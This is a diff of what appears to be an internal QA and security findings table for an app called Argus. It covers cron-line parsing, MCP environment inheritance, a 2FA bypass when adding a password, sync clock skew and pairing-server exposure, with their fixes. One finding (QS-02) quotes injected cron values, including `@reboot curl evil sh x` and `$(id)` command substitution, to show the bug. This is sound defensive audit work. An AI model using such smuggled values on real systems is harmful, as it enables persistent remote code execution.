@@ -21,8 +21,15 @@ Scope: only what docs/qa/desktop-dev did not already cover. Items in that report
 | QS-02 | S2 | internal/sched/sched.go parse | Any five words were accepted as a "cron line" and written to the crontab as-is: `when="@reboot curl evil sh x"` installs a job that runs `curl evil sh x ...` at every boot, disguised as a schedule. Also `0 9 * * $(id)` and `* * * * *;touch` were accepted. | Fixed: each of the five fields must be a cron time field. |
 | QS-03 | S3 | internal/sched/sched.go parse | `every 90m` became `*/90 * * * *` (cron runs it hourly, Task Scheduler every 90 min); `every 25h` wrote an invalid crontab step. | Fixed: minutes >= 60 must be whole hours (converted), hours must be < 24. |
 | QS-04 | S3 | internal/connect/mcp.go dialStdio | Local MCP servers inherit Argus's whole environment when they have env set (and all of it otherwise). No secrets are in Argus's env today, so this is hardening only. | Open (after launch). |
-| QS-05 | S3 | cloud/src/password.ts setPassword | An account created with Google/GitHub can have a password added with only a session (no 2FA, no re-auth), and other sessions are not ended. A stolen session becomes a permanent password login. | Open: require the second factor (or a fresh sign-in) before adding a password. |
+| QS-05 | S2 | cloud/src/password.ts setPassword | An account created with Google/GitHub could have a password added with only a session (no 2FA), and other sessions were not ended. A stolen session became a permanent password login past 2FA. | Fixed (second commit): with 2FA on, the first password needs an app/recovery code or an emailed code (`/v1/auth/2fa/email/send` purpose `password`); setting a password always ends the other sessions. test/qastrict.test.ts fails before, passes after; 83/83. |
 | QS-06 | S3 | internal/keystore/sync.go Merge | Newest timestamp wins per provider; a device with its clock far ahead wins every later sync until its time passes. | Open (after launch): clamp remote `t` to server time. |
+
+## Second round (fixes for items reported earlier but not patched on any branch)
+| ID | Was | Fix |
+|---|---|---|
+| R1 | findings-gocore.md R1: internal/connect/mcp.go called `cmd.Wait()` twice (race, fails TestMCPConfigStdioEnv under -race) | The stdout reader is the only caller of Wait; Close waits on its `exited` channel, kills after 2 s, and never hangs on a grandchild holding stdout. `go test -race -count=3 ./internal/connect` clean. |
+| SEC-06a | findings-security.md SEC-06(a): pairing server on :7377 answers any interface | `pairPeerGuard` refuses peers outside private, link-local, loopback and Tailscale/CGNAT ranges before any handler runs. Still listens on all interfaces so a new Wi-Fi/Tailscale address works. pair_peer_test.go. |
+| QS-05 | above | above |
 
 ## Reviewed, nothing found
 keystore file store (0600, temp+rename), key-sync AES-GCM (random nonce, AAD, length checks; documented as not end-to-end), biolock seal/open crypto, file-tool symlink containment (realPath on both sides), MCP SSE endpoint origin check, cloud 2FA/TOTP/reset flows.
